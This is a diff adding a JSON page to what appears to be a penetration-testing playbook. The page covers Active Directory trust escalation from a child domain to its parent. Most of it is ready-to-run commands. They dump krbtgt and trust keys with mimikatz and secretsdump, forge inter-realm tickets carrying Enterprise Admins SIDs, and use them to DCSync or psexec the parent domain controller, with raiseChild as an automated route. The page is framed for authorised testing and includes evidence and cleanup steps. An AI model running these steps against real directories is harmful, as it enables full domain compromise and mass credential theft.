@@ -1,0 +1,467 @@
+{
+ "slug": "ad-trusts",
+ "title": "AD Trusts — Child, Parent, Forest & Double Hop",
+ "navTitle": "",
+ "icon": "🌉",
+ "sector": "ad",
+ "group": "ad",
+ "groupLabel": "Active Directory",
+ "kind": "ad",
+ "order": 60,
+ "reviewed": "2026-12-06",
+ "tags": [
+  "trusts"
+ ],
+ "description": "a domain trust is a Kerberos referral. If you control the child domain's `krbtgt`, you can mint an inter-realm ticket for the parent and add the parent's high-privilege SIDs to it. Whether that works depends on the trust direction, SID filtering and selective authentication — so map the trust before you forge anything. Cross-forest trusts block more than parent-child trusts; the double-hop problem is a separate limit that bites after you land.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "ad-trusts-map-the-trust",
+   "title": "Map the trust",
+   "rawTitle": "Map the trust",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ad-trusts-01",
+     "n": "01",
+     "title": "Enumerate domains, direction and attributes",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "nltest /domain_trusts /all_trusts /v\nGet-ADTrust -Filter * | Select-Object Name,Direction,ForestTransitive,SIDFilteringQuarantined,SelectiveAuthentication"
+      },
+      {
+       "lang": "bash",
+       "code": "impacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>\nldapsearch -x -H \"ldap://<DOMAIN_CONTROLLER_IP>\" -D \"<USERNAME>@<DOMAIN>\" -w '<PASSWORD>' \\\n  -b \"dc=<DOMAIN_PART1>,dc=<DOMAIN_PART2>\" \"(objectClass=trustedDomain)\" \\\n  trustPartner trustDirection trustAttributes"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the trusting and trusted domains, `Direction` (inbound, outbound or bidirectional), `ForestTransitive`, and whether SID filtering or selective authentication is set. `lookupsid` confirms which SIDs the target will reveal.",
+      "decision": "a parent-child trust with SID filtering off → Step 03. A forest trust with quarantine on → Step 06 before you spend time forging.",
+      "next": "Step 02.",
+      "mistake": "treating every trust as bidirectional. Direction decides which domain's key forges a ticket the other will accept.",
+      "evidence": "the trust list with direction and attributes, and the SIDs enumerated."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ad-trusts-02",
+     "n": "02",
+     "title": "Collect the trust key and both SIDs",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "mimikatz.exe \"privilege::debug\" \"lsadump::trust /patch\" \"exit\"\nmimikatz.exe \"lsadump::dcsync /domain:<DOMAIN> /user:krbtgt\" \"exit\""
+      },
+      {
+       "lang": "bash",
+       "code": "impacket-secretsdump -just-dc-user krbtgt \"<DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>\"\nimpacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP> | grep -E \"Domain SID|Enterprise|Domain Admins\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "domain admin (or equivalent) in the domain whose key you need. The trust key is the `krbtgt` hash of that domain.",
+      "lookFor": "an `[Out] <TRUST_DOMAIN>` block with the inter-realm key, the child domain SID, and the parent's `Enterprise Admins` RID (519). `secretsdump` gives the same key as the `krbtgt` NT hash.",
+      "decision": "the key and both SIDs are in hand → Step 03. Only the child SID → enumerate the parent over the trust (Step 01) and try again.",
+      "next": "Step 03.",
+      "mistake": "using a normal account's hash. The trust key comes from the domain's `krbtgt`, not from a user.",
+      "evidence": "the trust name, the key (stored per the engagement rules), and both SIDs."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-cross-the-boundary",
+   "title": "Cross the boundary",
+   "rawTitle": "Cross the boundary",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ad-trusts-03",
+     "n": "03",
+     "title": "Forge an inter-realm TGT with SID history",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-ticketer -nthash <TRUST_KEY> -domain <DOMAIN> -domain-sid <DOMAIN_SID> \\\n  -extra-sid <EXTRA_SID> <USERNAME>\nexport KRB5CCNAME=\"$PWD/<USERNAME>.ccache\"\nklist"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `.ccache` whose ticket is for the target domain and carries the extra SID. `klist` shows the principal and the realm.",
+      "decision": "the ticket is issued locally → Step 04. `KDC_ERR_S_PRINCIPAL_UNKNOWN` or access denied → the SID filtering check in Step 06 applies.",
+      "next": "Step 04.",
+      "mistake": "putting the parent's key in `-nthash` with the child's `-domain`. The key, domain and SID must describe the same side of the trust.",
+      "evidence": "the `ticketer` command, the SIDs used, and the resulting cache."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ad-trusts-04",
+     "n": "04",
+     "title": "Use the ticket against the parent",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-secretsdump -k -no-pass -just-dc \"<TRUST_DOMAIN>/administrator@<DC_HOSTNAME>.<TRUST_DOMAIN>\"\nimpacket-psexec -k -no-pass \"<TRUST_DOMAIN>/administrator@<DC_HOSTNAME>.<TRUST_DOMAIN>\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the parent DC's `krbtgt` hash or a SYSTEM shell. The ticket, not a password, carries the access.",
+      "decision": "DCSync works → the trust is fully crossed; record the parent hash and stop. Access denied → the SID was filtered or the service principal is wrong; go to Step 06.",
+      "next": "Step 08.",
+      "mistake": "using an IP address. Kerberos tickets are issued for hostnames, so the target must be addressed by FQDN with working DNS.",
+      "evidence": "the command, the parent accounts dumped, and the identity used."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ad-trusts-05",
+     "n": "05",
+     "title": "Windows route: golden ticket and `raiseChild`",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "mimikatz.exe \"kerberos::golden /user:fake /domain:<DOMAIN> /sid:<DOMAIN_SID> /sids:<EXTRA_SID> /rc4:<TRUST_KEY> /ptt\" \"exit\"\nklist\ndir \\\\<DC_HOSTNAME>.<TRUST_DOMAIN>\\c$"
+      },
+      {
+       "lang": "bash",
+       "code": "impacket-raiseChild -target-exec <DC_HOSTNAME>.<TRUST_DOMAIN> <DOMAIN>/<USERNAME>:<PASSWORD>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "an injected ticket in `klist` and the parent DC's administrative share opening, or `raiseChild` walking the trust and dumping the parent automatically.",
+      "decision": "the share opens → Step 08. `raiseChild` fails at a step → read which lookup or ticket request failed; it is usually SID filtering or a missing trust key.",
+      "next": "Step 08.",
+      "mistake": "injecting the forged ticket into a session that already holds a valid parent TGT. Purge first, or use a sacrificial logon session.",
+      "evidence": "the forged ticket parameters (without the key), `klist`, and the resource reached."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-limits-and-follow-through",
+   "title": "Limits and follow-through",
+   "rawTitle": "Limits and follow-through",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ad-trusts-06",
+     "n": "06",
+     "title": "Check what the trust actually lets through",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <DC_HOSTNAME>.<TRUST_DOMAIN> -u <USERNAME> -p '<PASSWORD>' --shares\nnxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' --query \"(objectClass=trustedDomain)\" \"*\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`SIDFilteringQuarantined: True` (the default for forest trusts) means `-extra-sid` is stripped. `SelectiveAuthentication` means the account needs \"Allowed to authenticate\" on the resource. Parent-child trusts usually leave filtering off for the child's own SIDs but still filter forest-external ones.",
+      "decision": "filtering is off → the forged ticket works. Filtering is on → only tickets for SIDs the trust accepts work; pivot to a resource in the trusting domain you already own instead.",
+      "next": "Step 07 or Step 08.",
+      "mistake": "assuming a forest trust behaves like a parent-child trust. SID filtering is exactly the difference.",
+      "evidence": "the trust attributes, the flag set, and the request that succeeded or failed."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ad-trusts-07",
+     "n": "07",
+     "title": "Work around the Kerberos double hop",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": "Enter-PSSession -ComputerName <TARGET_HOST> -Credential (Get-Credential)\n# inside the session, this fails: the ticket cannot be delegated to a third host\nInvoke-Command -ComputerName <DC_HOSTNAME>.<TRUST_DOMAIN> -ScriptBlock { whoami }"
+      },
+      {
+       "lang": "bash",
+       "code": "nxc winrm <TARGET_HOST> -u <USERNAME> -p '<PASSWORD>' -x \"whoami\"\nimpacket-psexec \"<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_HOST>\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a session on host A and a need to reach host B from A. Without delegation, A cannot forward your ticket to B.",
+      "lookFor": "`Access is denied` or a logon failure on the second hop while the first hop works. Running the same command from Kali avoids the hop entirely.",
+      "decision": "the second hop fails → run the command from Kali against B, or use a host with unconstrained delegation. Delegation is configured → use it, and record that it was.",
+      "next": "Step 08.",
+      "mistake": "re-entering credentials inside the remote session and expecting a new ticket. `Enter-PSSession` does not create a delegatable one.",
+      "evidence": "the failing command, the error, the workaround used, and the successful second-hop output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ad-trusts-08",
+     "n": "08",
+     "title": "Prove the boundary and clean up",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "kdestroy -A 2>/dev/null\nrm -f <USERNAME>.ccache"
+      },
+      {
+       "lang": "text",
+       "code": "klist purge"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a short proof — the parent account dumped or the parent share listed — attached to the trust it came through. Then an empty cache and no forged tickets left behind.",
+      "decision": "the report needs the finding → state the trust, the key source, the SID injected and the access proved. Finished → purge every ticket and remove the cache.",
+      "next": "reporting.",
+      "mistake": "reporting \"Domain Admin\" without saying which domain. A child-to-parent escalation is a different finding from owning the forest root.",
+      "evidence": "the trust pair, the proof of access, the SIDs used, and the purge confirmation."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "trusts",
+     "tags": [
+      "trusts"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Bidirectional parent-child trust",
+       "Forge with the child key (Step 03)",
+       "Use the parent's key"
+      ],
+      [
+       "Trust key unavailable",
+       "DCSync `krbtgt` first (Step 02)",
+       "Guess the key"
+      ],
+      [
+       "`SIDFilteringQuarantined: True`",
+       "Expect `-extra-sid` to be stripped (Step 06)",
+       "Retry the same ticket"
+      ],
+      [
+       "Selective authentication set",
+       "Use an allowed account (Step 06)",
+       "Forge a random user"
+      ],
+      [
+       "First hop works, second fails",
+       "Run from Kali (Step 07)",
+       "Re-enter credentials remotely"
+      ],
+      [
+       "Access proves out",
+       "Record the trust and the domain (Step 08)",
+       "Claim forest-wide admin"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`ticketer` output ignored",
+       "Wrong domain/SID pairing",
+       "Re-check both SIDs and the key source"
+      ],
+      [
+       "`KDC_ERR_S_PRINCIPAL_UNKNOWN`",
+       "IP instead of FQDN",
+       "Use the host's FQDN and DNS"
+      ],
+      [
+       "Access denied after injection",
+       "SID filtered",
+       "Check the trust attributes (Step 06)"
+      ],
+      [
+       "`raiseChild` fails midway",
+       "Missing rights or key",
+       "Read the failing step, dump `krbtgt` first"
+      ],
+      [
+       "Second hop denied",
+       "No delegation",
+       "Run from Kali or use a delegation host"
+      ],
+      [
+       "Ticket works, then stops",
+       "Expired or purged",
+       "Request a fresh one"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The trust list with direction, transitivity and filtering flags.",
+      "The key source (DCSync or `lsadump::trust`) and both SIDs.",
+      "The forged ticket parameters and the cache it produced.",
+      "The parent resource reached and the identity that reached it.",
+      "The double-hop workaround, if used, and the purge commands."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`nltest /?`, `impacket-ticketer -h`, `impacket-raiseChild -h`.",
+      "Mimikatz:",
+      "Impacket:",
+      "AD trust direction and SID filtering:",
+      "Kerberos double hop:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ad-trusts-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `impacket-ticketer`, `impacket-secretsdump`, `impacket-lookupsid`, `impacket-raiseChild`, `impacket-psexec`, `ldapsearch`, `nxc` and `klist`. Mimikatz, `nltest` and the PowerShell AD module are Windows-side and were not executed here. No trust was abused, so every step is **Documented**. Trust direction, SID filtering, selective authentication and delegation are environment dependent; Steps 02–07 are **Advanced** because they cross a domain boundary."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 8,
+ "commandCount": 13
+}
